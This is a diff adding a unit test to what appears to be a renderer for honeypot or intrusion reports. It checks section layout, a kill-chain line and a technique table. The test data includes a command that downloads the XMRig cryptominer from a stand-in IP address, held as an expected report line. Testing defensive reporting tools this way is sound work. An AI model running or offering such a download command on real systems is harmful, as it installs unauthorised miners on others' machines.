@@ -311,6 +311,20 @@ class Render(unittest.TestCase):
         self.assertEqual(sum(ln.startswith("## 9.") for ln in md.splitlines()), 1)   # fake one is inside `code`
         self.assertIn(report_render.BACKTICK + "id" + report_render.BACKTICK, md)
 
+    def test_progression_and_table_shape(self):
+        s, b = miner_brief()
+        r = report_schema.validate(good_answer(), b, TECHNIQUES)
+        md = report_render.render(s, b, r, {}, TECHNIQUES)
+        sec4 = md.split("## 4.")[1].split("## 5.")[0]
+        self.assertNotIn("`nproc`", sec4)                 # low-danger lines are not repeated
+        self.assertIn("`wget http://203.0.113.45/x/xmrig.tar.gz`", sec4)
+        self.assertIn("**Kill Chain:** Reconnaissance > Actions on Objectives", sec4)
+        lines = md.split("## 5.")[1].split("## 6.")[0].strip().splitlines()
+        rows = [i for i, ln in enumerate(lines) if ln.startswith("|")]
+        self.assertEqual(len(rows), 2 + 3)               # header, separator, 3 techniques
+        self.assertEqual(rows, list(range(rows[0], rows[0] + len(rows))))   # one table, no gaps
+        self.assertNotIn("AI-written", md)
+
     def test_passwords_only_in_login_section(self):
         s, b = miner_brief()
         md = report_render.render(s, b, None, {}, TECHNIQUES)
